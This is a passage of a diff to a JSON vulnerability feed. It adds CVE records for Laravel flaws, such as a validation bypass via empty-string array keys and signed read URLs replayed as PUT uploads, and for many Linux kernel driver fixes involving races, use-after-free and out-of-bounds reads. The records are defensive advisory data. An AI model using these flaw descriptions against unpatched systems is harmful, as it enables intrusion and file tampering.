       "description": "Laravel is a web application framework. Prior to 13.43.0 and 12.73.0, When validated input contains an array element whose key is an empty string, such as {\"items\": {\"\": {\"name\": \"...\"}}} in a JSON request, the rules attached to items.* are never applied to that element. ValidationRuleParser already matches empty segments with [^\\.]*, but ValidationData::extractValuesForWildcards() and Validator::getExplicitKeys() still use [^.]+, so the element is never gathered and wildcard parameters such as required_if:users.*.role,admin are not resolved for it. Rules like Rule::forEach() or array:name,qty on items.* are silently skipped for that element. This issue is fixed in versions 13.43.0 and 12.73.0.",
       "published": "2026-12-02T23:18:40.893",
-      "updated": "2026-12-03T21:45:22.920",
+      "updated": "2026-12-05T05:19:40.010",
       "cvss": 5.4,
       "cvss_vector": "CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:L/I:L/A:N",
       "severity": "medium",
@@ -165172,7 +165151,7 @@
       "ransomware": false,
       "ssvc_exploitation": "",
       "epss": 0.00426,
-      "epss_percentile": 0.38819,
+      "epss_percentile": 0.3878,
       "x_mentions": null,
       "sources": [
         "nvd"
@@ -167650,6 +167629,54 @@
         "popularity": 20,
         "cvss": 4.0,
         "epss": 0.0
+      },
+      "ai_analysis": ""
+    },
+    {
+      "id": "CVE-2026-142648",
+      "aliases": [],
+      "title": "",
+      "description": "Laravel is a web application framework. Prior to 13.26.0 and 12.67.0, A temporary signed read URL for a private local-storage object can be replayed as a PUT upload to the same URL path. The route signature authenticates only the URL and query string, while the read/write mode is determined later from request input. This vulnerability allows to overwrite files using a read-only temporary signed URL. This issue is fixed in versions 13.26.0 and 12.67.0.",
+      "published": "2026-12-03T00:18:07.447",
+      "updated": "2026-12-05T05:19:40.730",
+      "cvss": 4.9,
+      "cvss_vector": "CVSS:3.1/AV:N/AC:L/PR:H/UI:N/S:U/C:N/I:H/A:N",
+      "severity": "medium",
+      "cpes": [],
+      "packages": [],
+      "vendor_products": [],
+      "references": [
+        "https://github.com/laravel/framework/commit/2d3d4655f4bba6da039d6a3467c16dc89369c0c2",
+        "https://github.com/laravel/framework/pull/61145",
+        "https://github.com/laravel/framework/releases/tag/v12.67.0",
+        "https://github.com/laravel/framework/releases/tag/v13.26.0",
+        "https://github.com/laravel/framework/security/advisories/GHSA-gvpq-g4gw-8p4x"
+      ],
+      "exploit_ref": false,
+      "kev": false,
+      "kev_date_added": "",
+      "ransomware": false,
+      "ssvc_exploitation": "",
+      "epss": 0.00585,
+      "epss_percentile": 0.49391,
+      "x_mentions": null,
+      "sources": [
+        "nvd"
+      ],
+      "category": "vuln",
+      "resolved_at": "",
+      "first_seen": "2026-12-03T13:52:07.705853+00:00",
+      "matched": [
+        "laravel"
+      ],
+      "match_type": "keyword",
+      "tier": 2,
+      "score": 23.9,
+      "level": "low",
+      "score_breakdown": {
+        "popularity": 14.0,
+        "cvss": 9.8,
+        "epss": 0.1
       },
       "ai_analysis": ""
     },
@@ -266369,6 +266396,3167 @@
       "category": "vuln",
       "resolved_at": "",
       "first_seen": "2026-12-03T13:52:07.705853+00:00",
+      "matched": [
+        "linux-kernel"
+      ],
+      "match_type": "keyword",
+      "tier": 1,
+      "score": 21.0,
+      "level": "low",
+      "score_breakdown": {
+        "popularity": 21.0
+      },
+      "ai_analysis": ""
+    },
+    {
+      "id": "CVE-2026-143431",
+      "aliases": [],
+      "title": "net: lan966x: do not warn on MAC entries that are not port destined",
+      "description": "In the Linux kernel, the following vulnerability has been resolved:\n\nnet: lan966x: do not warn on MAC entries that are not port destined\n\nlan966x_mac_irq_handler() scans the rows of the MAC table that the\nanalyzer reports as changed, reads back all four columns of each row and\ntreats ANA_MACACCESS.DEST_IDX as a port number.\n\nBefore this patch, a destination index above num_phys_ports hits a\nWARN_ON(). The driver installs such entries itself:\nlan966x_mac_cpu_learn() uses PGID_CPU, and L2 multicast entries use a\ngeneral-purpose PGID. A row holding one of them is read back whenever\nanother entry in the same row is learned or aged out, so the scan warns\nin normal operation, repeatedly once the MAC table is busy.\n\nSkipping such a column is already the right behaviour. Drop the\nWARN_ON() and keep the bounds check as a plain filter.\n\nFound by an AI code review agent. Reproduced on a lan9668 board by\nbridging two ports with a 10 s ageing time and sending three rounds of\n2048 new source MACs: the base kernel warned 42 times from\nlan966x_mac_irq_process(), the fixed kernel did not warn.",
+      "published": "2026-12-05T01:41:11.514Z",
+      "updated": "2026-12-05T03:19:54.707",
+      "cvss": null,
+      "cvss_vector": "",
+      "severity": "",
+      "cpes": [],
+      "packages": [],
+      "vendor_products": [
+        "Linux Linux"
+      ],
+      "references": [
+        "https://git.kernel.org/stable/c/3f3fdfbbc053d4837161ce106d3b1434c18d1abd",
+        "https://git.kernel.org/stable/c/395854c19d84d04dcd536ff39d1cf6f328ec90cd",
+        "https://git.kernel.org/stable/c/c21a9a1d17bd4dc61bc508c34f7bce8fb3b89169",
+        "https://git.kernel.org/stable/c/2c2017222291f83d83b2540de473402741d74311",
+        "https://git.kernel.org/stable/c/d671999250049a2a551e2d03e56829ffcb52d705",
+        "https://git.kernel.org/stable/c/2cffcf1aeabb187e4f08fe4f5363128a3c45d786"
+      ],
+      "exploit_ref": false,
+      "kev": false,
+      "kev_date_added": "",
+      "ransomware": false,
+      "ssvc_exploitation": "",
+      "epss": null,
+      "epss_percentile": null,
+      "x_mentions": null,
+      "sources": [
+        "cve.org",
+        "nvd"
+      ],
+      "category": "vuln",
+      "resolved_at": "",
+      "first_seen": "2026-12-05T07:49:38.496477+00:00",
+      "matched": [
+        "linux-kernel"
+      ],
+      "match_type": "keyword",
+      "tier": 1,
+      "score": 21.0,
+      "level": "low",
+      "score_breakdown": {
+        "popularity": 21.0
+      },
+      "ai_analysis": ""
+    },
+    {
+      "id": "CVE-2026-143432",
+      "aliases": [],
+      "title": "pppoe: drop discovery frames with no MAC header",
+      "description": "In the Linux kernel, the following vulnerability has been resolved:\n\npppoe: drop discovery frames with no MAC header\n\nCommit 8540827ebac6 (\"pppoe: fix reception of frames with no mac\nheader\") drops PPPoE session frames with no MAC header to avoid reading\nuninitialized memory.\n\nApply the same to PPPoE discovery frames, as both functions read\neth_hdr(skb)->h_source.\n\nFound by LLM static analysis, and reproduced using the same TUN\ninjection as described in the mentioned commit.",
+      "published": "2026-12-05T01:41:12.469Z",
+      "updated": "2026-12-05T03:19:54.837",
+      "cvss": null,
+      "cvss_vector": "",
+      "severity": "",
+      "cpes": [],
+      "packages": [],
+      "vendor_products": [
+        "Linux Linux"
+      ],
+      "references": [
+        "https://git.kernel.org/stable/c/448f9858d2761598cea7cfb71bb2c82e6c89f021",
+        "https://git.kernel.org/stable/c/4007716042732e2fd6b356bd8c9032fb899fc3b4",
+        "https://git.kernel.org/stable/c/415b2dc9bceaffa6e631ed09789721804f8f90d3",
+        "https://git.kernel.org/stable/c/0dfaa6748ee695f1389dff54d6b338d25d1ce6fc",
+        "https://git.kernel.org/stable/c/c22199cc98f760729cd8d618eb3dd7b79c2b5141",
+        "https://git.kernel.org/stable/c/d299ec8dd1a79f1aed7967404fff79f0606c67fc",
+        "https://git.kernel.org/stable/c/096c263e91e324d46c2c0cc6789081015819eaaa",
+        "https://git.kernel.org/stable/c/406bf2dc8d6d3e93fdae0b66d2ae99b6b62e479c"
+      ],
+      "exploit_ref": false,
+      "kev": false,
+      "kev_date_added": "",
+      "ransomware": false,
+      "ssvc_exploitation": "",
+      "epss": null,
+      "epss_percentile": null,
+      "x_mentions": null,
+      "sources": [
+        "cve.org",
+        "nvd"
+      ],
+      "category": "vuln",
+      "resolved_at": "",
+      "first_seen": "2026-12-05T07:49:38.496477+00:00",
+      "matched": [
+        "linux-kernel"
+      ],
+      "match_type": "keyword",
+      "tier": 1,
+      "score": 21.0,
+      "level": "low",
+      "score_breakdown": {
+        "popularity": 21.0
+      },
+      "ai_analysis": ""
+    },
+    {
+      "id": "CVE-2026-143433",
+      "aliases": [],
+      "title": "ibmveth: wait for the RX poll to return before freeing the RX queue",
+      "description": "In the Linux kernel, the following vulnerability has been resolved:\n\nibmveth: wait for the RX poll to return before freeing the RX queue\n\nnapi_disable() returns once ibmveth_poll() has called\nnapi_complete_done(), but the poll is not finished: it then re-enables\nthe interrupt and calls ibmveth_rxq_pending_buffer(), which reads the\nRX queue. ibmveth_close() can free that queue in the meantime, and the\nlate enable can leave the interrupt unmasked after close() masked it.\nThe request_irq() failure path in ibmveth_open() frees the same memory\nafter napi_disable() too.\n\nCall synchronize_net() after napi_disable() on both paths. Every\ncaller of ibmveth_poll() runs it with bottom halves or interrupts\ndisabled, so this waits for the poll to return.\n\nFound in review of the ibmveth multi-queue RX series and confirmed by\ncode inspection; also raised by the Sashiko review of the first version\nof this series. The race was not reproduced. Tested on a POWER10 LPAR\nunder an incoming ping flood with 30 rapid link down/up cycles and 30\nrapid MTU cycles (1500 <-> 9000); ran cleanly with no warnings or\nfaults. No kernel selftests cover ibmveth.",
+      "published": "2026-12-05T01:41:13.376Z",
+      "updated": "2026-12-05T03:19:54.980",
+      "cvss": null,
+      "cvss_vector": "",
+      "severity": "",
+      "cpes": [],
+      "packages": [],
+      "vendor_products": [
+        "Linux Linux"
+      ],
+      "references": [
+        "https://git.kernel.org/stable/c/7bbcdde3f61ed0cfebf9d614bee95b83079462e4",
+        "https://git.kernel.org/stable/c/d924391b9de70540952428aafd30636efabaa95b",
+        "https://git.kernel.org/stable/c/3ac536b1897f40e8077259f030d2a204f88f0842",
+        "https://git.kernel.org/stable/c/44897b0912a00119639bf75b0bdbcd6a2b76095b",
+        "https://git.kernel.org/stable/c/cae35642acea824a55107a8433ba0774931718c8",
+        "https://git.kernel.org/stable/c/9e32c90c14aa1d3b4d956c3d8cec6992b7238e86",
+        "https://git.kernel.org/stable/c/f06e26d0970f71b60e7244446a0fc601a57377f0",
+        "https://git.kernel.org/stable/c/3f872b34368c7c1d2a8900950e0fee4cb4dd9a34"
+      ],
+      "exploit_ref": false,
+      "kev": false,
+      "kev_date_added": "",
+      "ransomware": false,
+      "ssvc_exploitation": "",
+      "epss": null,
+      "epss_percentile": null,
+      "x_mentions": null,
+      "sources": [
+        "cve.org",
+        "nvd"
+      ],
+      "category": "vuln",
+      "resolved_at": "",
+      "first_seen": "2026-12-05T07:49:38.496477+00:00",
+      "matched": [
+        "linux-kernel"
+      ],
+      "match_type": "keyword",
+      "tier": 1,
+      "score": 21.0,
+      "level": "low",
+      "score_breakdown": {
+        "popularity": 21.0
+      },
+      "ai_analysis": ""
+    },
+    {
+      "id": "CVE-2026-143434",
+      "aliases": [],
+      "title": "net: bcmasp: validate minimum RX packet size in bcmasp_rx_poll()",
+      "description": "In the Linux kernel, the following vulnerability has been resolved:\n\nnet: bcmasp: validate minimum RX packet size in bcmasp_rx_poll()\n\nIn bcmasp_rx_poll(), the driver removes a 2-byte alignment pad and\noptionally strips the ETH_FCS_LEN CRC from received packets before\npassing them to eth_type_trans().\n\nIf the hardware reports a descriptor size smaller than the sum of the\n2-byte pad, the Ethernet header (ETH_HLEN), and optional CRC\n(ETH_FCS_LEN), subtracting the pad and CRC lengths underflows u32 len.\nThis adds ~4 GiB to rx_bytes statistics, while the undersized frame\nreaches eth_type_trans(), which reads past skb->len into stale buffer\ndata.\n\nCheck that desc->size is at least (2 + ETH_HLEN + (crc_fwd ? ETH_FCS_LEN\n: 0)) before proceeding to process the descriptor.",
+      "published": "2026-12-05T01:41:14.350Z",
+      "updated": "2026-12-05T03:19:55.123",
+      "cvss": null,
+      "cvss_vector": "",
+      "severity": "",
+      "cpes": [],
+      "packages": [],
+      "vendor_products": [
+        "Linux Linux"
+      ],
+      "references": [
+        "https://git.kernel.org/stable/c/57c32d7640b26e494f9d8f5ff4ec3d82d09c52b1",
+        "https://git.kernel.org/stable/c/85cef2c7dff5086ed30a1e275ae8764f8ef8299d",
+        "https://git.kernel.org/stable/c/d3d8e29f3ecc6413e7cb61d1e776728e8c194852",
+        "https://git.kernel.org/stable/c/c13103e247cbfbb0a39bddadbb69efaa441092a6",
+        "https://git.kernel.org/stable/c/07b624d2f5a4517d7d0022fbd4aef17e884b5686"
+      ],
+      "exploit_ref": false,
+      "kev": false,
+      "kev_date_added": "",
+      "ransomware": false,
+      "ssvc_exploitation": "",
+      "epss": null,
+      "epss_percentile": null,
+      "x_mentions": null,
+      "sources": [
+        "cve.org",
+        "nvd"
+      ],
+      "category": "vuln",
+      "resolved_at": "",
+      "first_seen": "2026-12-05T07:49:38.496477+00:00",
+      "matched": [
+        "linux-kernel"
+      ],
+      "match_type": "keyword",
+      "tier": 1,
+      "score": 21.0,
+      "level": "low",
+      "score_breakdown": {
+        "popularity": 21.0
+      },
+      "ai_analysis": ""
+    },
+    {
+      "id": "CVE-2026-143435",
+      "aliases": [],
+      "title": "ALSA: pcm: Protect channel-map reads against runtime detach",
+      "description": "In the Linux kernel, the following vulnerability has been resolved:\n\nALSA: pcm: Protect channel-map reads against runtime detach\n\nChannel-map controls remain accessible between PCM opens. In-tree HDA\ncode publishes the generic controls through add_std_chmaps(), so a\nSNDRV_CTL_IOCTL_ELEM_READ can overlap the final close of the same PCM\nsubstream.\n\npcm_chmap_ctl_get() checks substream->runtime and later reads its channel\ncount. Final close clears and frees that runtime under pcm->open_mutex,\nwhile the control callback holds only controls_rwsem:\n\n  Control GET                         Final PCM close\n  -----------                         ---------------\n  snd_ctl_elem_read()\n    down_read(controls_rwsem)\n    pcm_chmap_ctl_get()\n      check substream->runtime\n                                      lock(pcm->open_mutex)\n                                      snd_pcm_release_substream()\n                                        snd_pcm_detach_substream()\n                                          substream->runtime = NULL\n                                          kfree(runtime)\n                                      unlock(pcm->open_mutex)\n      substream->runtime->channels\n        NULL or freed-pointer access\n    up_read(controls_rwsem)\n\nReloading the cleared field can fault through NULL, while retaining the\nold pointer can access freed storage. controls_rwsem keeps the control\nalive, but does not serialize the matching PCM close.\n\nCopy the channel count under open_mutex and use that scalar for the map\nlookup. Use trylock with -EBUSY because snd_pcm_dev_disconnect() takes\nopen_mutex before removing controls under controls_rwsem; blocking in\nthe reverse order from GET could deadlock.",
+      "published": "2026-12-05T01:41:15.317Z",
+      "updated": "2026-12-05T03:19:55.237",
+      "cvss": null,
+      "cvss_vector": "",
+      "severity": "",
+      "cpes": [],
+      "packages": [],
+      "vendor_products": [
+        "Linux Linux"
+      ],
+      "references": [
+        "https://git.kernel.org/stable/c/f65e2c6c159b8d8a3235b7573d4bc176e5ee0d18",
+        "https://git.kernel.org/stable/c/69518e80c154952ce30b19c57c9a89754c4eee6a",
+        "https://git.kernel.org/stable/c/9b06541e4c36ee67cf909965e40ed654fd8d7ddf",
+        "https://git.kernel.org/stable/c/639fa18439ad62566c5f34230a91c4802b1fa26f",
+        "https://git.kernel.org/stable/c/2762cb36378cf162521cb6fcd073d1c39b3ffecd",
+        "https://git.kernel.org/stable/c/bb4834d5242c4829c0d8467ee68eb25a9bafc38d"
+      ],
+      "exploit_ref": false,
+      "kev": false,
+      "kev_date_added": "",
+      "ransomware": false,
+      "ssvc_exploitation": "",
+      "epss": null,
+      "epss_percentile": null,
+      "x_mentions": null,
+      "sources": [
+        "cve.org",
+        "nvd"
+      ],
+      "category": "vuln",
+      "resolved_at": "",
+      "first_seen": "2026-12-05T07:49:38.496477+00:00",
+      "matched": [
+        "linux-kernel"
+      ],
+      "match_type": "keyword",
+      "tier": 1,
+      "score": 21.0,
+      "level": "low",
+      "score_breakdown": {
+        "popularity": 21.0
+      },
+      "ai_analysis": ""
+    },
+    {
+      "id": "CVE-2026-143436",
+      "aliases": [],
+      "title": "netfilter: conntrack: fix unlikely UaF in gc worker",
+      "description": "In the Linux kernel, the following vulnerability has been resolved:\n\nnetfilter: conntrack: fix unlikely UaF in gc worker\n\nWhen early-drop scan is enabled, gc_worker() reads tmp->ct_net, resolves\ncnet with nf_ct_pernet(), and reads cnet->count with RCU read lock held but\nbefore acquiring a reference to tmp.\n\nIts unlikely but possible that the worker gets preempted before reading\ncnet->count while nf_conntrack_cleanup_net_list manages to unlink all\nconntracks and returns in the mean time.\nThis allows for the pernet memory to get free'd.\n\nOn resume, use after free would occur when the worker reads cnet->count.\n\nThis can be solved either via another synchronize_rcu() in\nnf_conntrack_cleanup_net_list or via cheaper flush_work().  If work\nwasn't running no race can happen as next call cannot observe\nalready-unlinked conntrack objects.\n\nThis is an LLM finding with no reproducer, but it appears to be correct.",
+      "published": "2026-12-05T01:41:16.245Z",
+      "updated": "2026-12-05T03:19:55.380",
+      "cvss": null,
+      "cvss_vector": "",
+      "severity": "",
+      "cpes": [],
+      "packages": [],
+      "vendor_products": [
+        "Linux Linux"
+      ],
+      "references": [
+        "https://git.kernel.org/stable/c/5eb6c498ba97c65056966759aaab9e16e6fb88f1",
+        "https://git.kernel.org/stable/c/fb2770d886057cd962bec407fd0c89d4bf7b2099",
+        "https://git.kernel.org/stable/c/ef38f9f49f33b16f1e5c3d024c5ce08d76e2b5b4",
+        "https://git.kernel.org/stable/c/3a2494170b4f21e4e76ded3ec6fdd961720c9c15",
+        "https://git.kernel.org/stable/c/121ffd619f0fc9b6b381d1cc10debd30b7554cdf",
+        "https://git.kernel.org/stable/c/c711be46cea5ff8cb405497b794b43afe0736a1c",
+        "https://git.kernel.org/stable/c/e71b7f7760d9d612d4a65c0080c219f20433f645",
+        "https://git.kernel.org/stable/c/9836164821a46af07428bb2a5e14137bf0c7bd6e"
+      ],
+      "exploit_ref": false,
+      "kev": false,
+      "kev_date_added": "",
+      "ransomware": false,
+      "ssvc_exploitation": "",
+      "epss": null,
+      "epss_percentile": null,
+      "x_mentions": null,
+      "sources": [
+        "cve.org",
+        "nvd"
+      ],
+      "category": "vuln",
+      "resolved_at": "",
+      "first_seen": "2026-12-05T07:49:38.496477+00:00",
+      "matched": [
+        "linux-kernel"
+      ],
+      "match_type": "keyword",
+      "tier": 1,
+      "score": 21.0,
+      "level": "low",
+      "score_breakdown": {
+        "popularity": 21.0
+      },
+      "ai_analysis": ""
+    },
+    {
+      "id": "CVE-2026-143437",
+      "aliases": [],
+      "title": "thermal/drivers/sprd: validate the sensor id from the device tree",
+      "description": "In the Linux kernel, the following vulnerability has been resolved:\n\nthermal/drivers/sprd: validate the sensor id from the device tree\n\nsprd_thm_probe() reads each sensor child node's \"reg\" property into\nsen->id and uses it without validation: to compute the sensor's\nregister offsets in sprd_thm_sensor_init(), as the thermal zone id, and\nfinally as an index into thm->sensor[], which has SPRD_THM_MAX_SENSOR\n(8) entries:\n\n\tret = of_property_read_u32(sen_child, \"reg\", &sen->id);\n\t...\n\tthm->sensor[sen->id] = sen;\n\nOnly the number of sensor nodes is checked against SPRD_THM_MAX_SENSOR.\nA \"reg\" value of 8 or more, or one that is negative once stored in the\nint sen->id, makes the register offsets point outside the sensor range\nand the final store land outside thm->sensor[], overwriting the fields\nthat follow it in struct sprd_thermal_data or other memory.\n\nReject an out-of-range id right after reading it, before it is used.\n\nThis does not address sparse ids, such as a single sensor with id 7:\nthey leave holes in thm->sensor[] that the later loops over\n0..nr_sensors-1 dereference. That needs a separate fix.\n\nFound by static analysis tool CodeQL.",
+      "published": "2026-12-05T01:41:17.171Z",
+      "updated": "2026-12-05T03:19:55.547",
+      "cvss": null,
+      "cvss_vector": "",
+      "severity": "",
+      "cpes": [],
+      "packages": [],
+      "vendor_products": [
+        "Linux Linux"
+      ],
+      "references": [
+        "https://git.kernel.org/stable/c/edc6ace8ded417ad4fb55b1796da079c9d9994a4",
+        "https://git.kernel.org/stable/c/96cdcc8636c3bbfe37bb9eb72d83439712d9bb1c",
+        "https://git.kernel.org/stable/c/5e3325fa3ad3bdd703b94f27ea45768681d2881c",
+        "https://git.kernel.org/stable/c/d21e20b3a2537affafaa4e9e0f69cf0a11857955",
+        "https://git.kernel.org/stable/c/a6e7f7cc84b3ac0d3891d22f6014431d62442953",
+        "https://git.kernel.org/stable/c/77e55f779c81495f66aa267f304429aaf2a56d45",
+        "https://git.kernel.org/stable/c/92d81fb62050a7da1c2bfb998ab6319aec1fdb3e",
+        "https://git.kernel.org/stable/c/b17d799ce49bfaad68be5ff3df995b3bd021a9d7"
+      ],
+      "exploit_ref": false,
+      "kev": false,
+      "kev_date_added": "",
+      "ransomware": false,
+      "ssvc_exploitation": "",
+      "epss": null,
+      "epss_percentile": null,
+      "x_mentions": null,
+      "sources": [
+        "cve.org",
+        "nvd"
+      ],
+      "category": "vuln",
+      "resolved_at": "",
+      "first_seen": "2026-12-05T07:49:38.496477+00:00",
+      "matched": [
+        "linux-kernel"
+      ],
+      "match_type": "keyword",
+      "tier": 1,
+      "score": 21.0,
+      "level": "low",
+      "score_breakdown": {
+        "popularity": 21.0
+      },
+      "ai_analysis": ""
+    },
+    {
+      "id": "CVE-2026-143438",
+      "aliases": [],
+      "title": "mailbox: pcc: Free the channel before unmapping the shared memory",
+      "description": "In the Linux kernel, the following vulnerability has been resolved:\n\nmailbox: pcc: Free the channel before unmapping the shared memory\n\nI am seeing a crash on PCC that is related to a an shared memory being\nunmapped before the IRQ is disabled, and the IRQ kicks in and hits the\nunmapped (NULL) address. This is a summary of what I see on my box:\n\n\tscmi_protocol scmi_dev.1: Message for 1 type 0 is not expected!\n\tUnable to handle kernel NULL pointer dereference at virtual address 0000000000000004\n\t __handle_irq_event_percpu+0x1c4/0x9e0\n\t handle_irq_event+0x98/0x218\n\t handle_fasteoi_irq+0x230/0x750\n\t generic_handle_domain_irq+0xac/0x138\n\t gic_handle_irq+0x344/0x740\n\t call_on_irq_stack+0x30/0x48\n\nThe trapping store is iowrite32(SCMI_SHMEM_FLAG_INTR_ENABLED,\n&shmem->header.flags), a write of 1 at offset 4 of a NULL base.\n\nBut, back to the problem, pcc_mbox_free_channel() unmaps the shared\nmemory and clears pchan->chan.shmem *before* freeing the IRQ (aka\ncalling mbox_free_channel()).\n\nThe interrupt is still live when the mapping goes away.\n\nFree the channel first, before the memory unmap. mbox_free_channel()\ncalls pcc_shutdown(), which frees the platform interrupt, and then unmap\nshared memory.",
+      "published": "2026-12-05T01:41:18.128Z",
+      "updated": "2026-12-05T03:19:55.690",
+      "cvss": null,
+      "cvss_vector": "",
+      "severity": "",
+      "cpes": [],
+      "packages": [],
+      "vendor_products": [
+        "Linux Linux"
+      ],
+      "references": [
+        "https://git.kernel.org/stable/c/4c0413dedc2f3b625c1e38322652bbcc1e319232",
+        "https://git.kernel.org/stable/c/15e85e98f4e8ecd179fb1d8281c13ee475dcb6d1",
+        "https://git.kernel.org/stable/c/0a4bff7d04987cbe7e83f53a93581540ebab2624",
+        "https://git.kernel.org/stable/c/6e76b5ad75e38fdc6f4c7f0b7b50b19c18a1b827",
+        "https://git.kernel.org/stable/c/8825d6836bfc56ef8651829cc2eb1255c7b33f1a",
+        "https://git.kernel.org/stable/c/4ac21f3fac3e8584fd395c59044a8e99ac618572"
+      ],
+      "exploit_ref": false,
+      "kev": false,
+      "kev_date_added": "",
+      "ransomware": false,
+      "ssvc_exploitation": "",
+      "epss": null,
+      "epss_percentile": null,
+      "x_mentions": null,
+      "sources": [
+        "cve.org",
+        "nvd"
+      ],
+      "category": "vuln",
+      "resolved_at": "",
+      "first_seen": "2026-12-05T07:49:38.496477+00:00",
+      "matched": [
+        "linux-kernel"
+      ],
+      "match_type": "keyword",
+      "tier": 1,
+      "score": 21.0,
+      "level": "low",
+      "score_breakdown": {
+        "popularity": 21.0
+      },
+      "ai_analysis": ""
+    },
+    {
+      "id": "CVE-2026-143439",
+      "aliases": [],
+      "title": "wifi: mac80211: init radiotap iter after length checks",
+      "description": "In the Linux kernel, the following vulnerability has been resolved:\n\nwifi: mac80211: init radiotap iter after length checks\n\nThe radiotap iterator initialization will already parse\nthe presence bitmaps, so it accesses a good part of the\nheader. This might not be present in the linear part of\nthe SKB, we haven't checked it at this point. Check the\nlengths first.",
+      "published": "2026-12-05T01:41:19.099Z",
+      "updated": "2026-12-05T03:19:55.820",
+      "cvss": null,
+      "cvss_vector": "",
+      "severity": "",
+      "cpes": [],
+      "packages": [],
+      "vendor_products": [
+        "Linux Linux"
+      ],
+      "references": [
+        "https://git.kernel.org/stable/c/cc07801e2dbe8b2f3075d1c00c471337c66eaf77",
+        "https://git.kernel.org/stable/c/d700d349602d833e5827fcfcef97710a47b6521e",
+        "https://git.kernel.org/stable/c/7b984d3e0593d39c0ebb15a8123bbeca984e3250",
+        "https://git.kernel.org/stable/c/3549ab93f995d4991965a26445956bb35d80a676",
+        "https://git.kernel.org/stable/c/e957bf70a0baa433c886921f1891b8a321f24b82",
+        "https://git.kernel.org/stable/c/f61fad975ced681821052b4d33abe388ff45bf27",
+        "https://git.kernel.org/stable/c/a9da56f46b23d1a152c8b9347db09a9d835b5b5a",
+        "https://git.kernel.org/stable/c/e3cf8da7e0c560db67ac5ee8c9197514bb298ea7"
+      ],
+      "exploit_ref": false,
+      "kev": false,
+      "kev_date_added": "",
+      "ransomware": false,
+      "ssvc_exploitation": "",
+      "epss": null,
+      "epss_percentile": null,
+      "x_mentions": null,
+      "sources": [
+        "cve.org",
+        "nvd"
+      ],
+      "category": "vuln",
+      "resolved_at": "",
+      "first_seen": "2026-12-05T07:49:38.496477+00:00",
+      "matched": [
+        "linux-kernel"
+      ],
+      "match_type": "keyword",
+      "tier": 1,
+      "score": 21.0,
+      "level": "low",
+      "score_breakdown": {
+        "popularity": 21.0
+      },
+      "ai_analysis": ""
+    },
+    {
+      "id": "CVE-2026-143440",
+      "aliases": [],
+      "title": "wifi: mt76: mt76x02: validate RX padding before use",
+      "description": "In the Linux kernel, the following vulnerability has been resolved:\n\nwifi: mt76: mt76x02: validate RX padding before use\n\nThe RX descriptor provides L2 and PN padding lengths that are used to\nlocate the CCMP IV and determine how many bytes to remove from the packet.\nThese lengths are not checked against the received skb length before the\nIV is read or mt76x02_remove_hdr_pad() is called.\n\nReject frames whose IV does not fit within the skb or whose header padding\nwould extend past the end of the skb.",
+      "published": "2026-12-05T01:41:20.026Z",
+      "updated": "2026-12-05T03:19:55.960",
+      "cvss": null,
+      "cvss_vector": "",
+      "severity": "",
+      "cpes": [],
+      "packages": [],
+      "vendor_products": [
+        "Linux Linux"
+      ],
+      "references": [
+        "https://git.kernel.org/stable/c/efb3af335fee43244be39c0b775ef4cf70f231b9",
+        "https://git.kernel.org/stable/c/7b9d9ea413dca2c736102c25cdc9fbca66d15b80",
+        "https://git.kernel.org/stable/c/d0d37ebd6be8a7375fe9be1c6f12915edb93e1b0",
+        "https://git.kernel.org/stable/c/0690351e2cd3a4a26b29472ee87f46576f08c642",
+        "https://git.kernel.org/stable/c/46203e95bcf506033e54191251db2cfe7a8701ff",
+        "https://git.kernel.org/stable/c/0e4aaee954253e539fa99bb7f76fe69b5893f35a",
+        "https://git.kernel.org/stable/c/9ad5277a9b5339ad72385b0351c53319596f4679",
+        "https://git.kernel.org/stable/c/baf375ca58eaa24503f9febac75c056852694c3a"
+      ],
+      "exploit_ref": false,
+      "kev": false,
+      "kev_date_added": "",
+      "ransomware": false,
+      "ssvc_exploitation": "",
+      "epss": null,
+      "epss_percentile": null,
+      "x_mentions": null,
+      "sources": [
+        "cve.org",
+        "nvd"
+      ],
+      "category": "vuln",
+      "resolved_at": "",
+      "first_seen": "2026-12-05T07:49:38.496477+00:00",
+      "matched": [
+        "linux-kernel"
+      ],
+      "match_type": "keyword",
+      "tier": 1,
+      "score": 21.0,
+      "level": "low",
+      "score_breakdown": {
+        "popularity": 21.0
+      },
+      "ai_analysis": ""
+    },
+    {
+      "id": "CVE-2026-143441",
+      "aliases": [],
+      "title": "wifi: mt76: mt7915: publish wcid before MCU add commands",
+      "description": "In the Linux kernel, the following vulnerability has been resolved:\n\nwifi: mt76: mt7915: publish wcid before MCU add commands\n\nmt7915_add_interface() enables the BSS/STA in firmware via\nmt7915_mcu_add_bss_info() and mt7915_mcu_add_sta() before publishing\ndev->mt76.wcid[idx] with rcu_assign_pointer(). Firmware can start\ngenerating tx-status/tx-free events referencing that wcid as soon as it\nprocesses those MCU commands, but mt76's rx/tx-free handlers (e.g.\nmt7915_mac_tx_free()) look up dev->mt76.wcid[idx] to service them, and\nwon't find it published yet. This can lead to memory corruption and\nkernel crashes shortly after an AP interface is brought up.\n\nThis ordering was introduced by commit 8e3e7567b8c1 (\"mt76: mt7915: add\nsta_rec with EXTRA_INFO_NEW for the first time only\"):\nmt7915_mcu_add_sta() derived its \"newly added\" flag from\n!rcu_access_pointer(dev->mt76.wcid[idx]), so the publish had to happen\nafter that call. Commit 33eb14f10290 (\"wifi: mt76: mt7915: use mac80211\n.sta_state op\") later replaced that flag with a caller-supplied `newly`\nargument to mt7915_mcu_add_sta(), now simply hardcoded to true, so the\nordering is no longer required.\n\nMove the rcu_assign_pointer() before the MCU add_bss_info/add_sta\ncalls, so that the wcid is visible to lookups before firmware is told\nit's live. This makes the ordering symmetric with\nmt7915_remove_interface(), which keeps the pointer published until\nafter the MCU disable commands have been issued.",
+      "published": "2026-12-05T01:41:20.951Z",
+      "updated": "2026-12-05T03:19:56.100",
+      "cvss": null,
+      "cvss_vector": "",
+      "severity": "",
+      "cpes": [],
+      "packages": [],
+      "vendor_products": [
+        "Linux Linux"
+      ],
+      "references": [
+        "https://git.kernel.org/stable/c/c22341288d8cddd2c9b61c1ae3685b736d0bc74a",
+        "https://git.kernel.org/stable/c/9e44db2b0d5c930e42c1e5e642e83ef63e9b45d4",
+        "https://git.kernel.org/stable/c/a514f9a45cc7501fa6edfb7ce20b58b537731afc",
+        "https://git.kernel.org/stable/c/a2d1c02c59f84e982179751bced5fb2fd5bb4212"
+      ],
+      "exploit_ref": false,
+      "kev": false,
+      "kev_date_added": "",
+      "ransomware": false,
+      "ssvc_exploitation": "",
+      "epss": null,
+      "epss_percentile": null,
+      "x_mentions": null,
+      "sources": [
+        "cve.org",
+        "nvd"
+      ],
+      "category": "vuln",
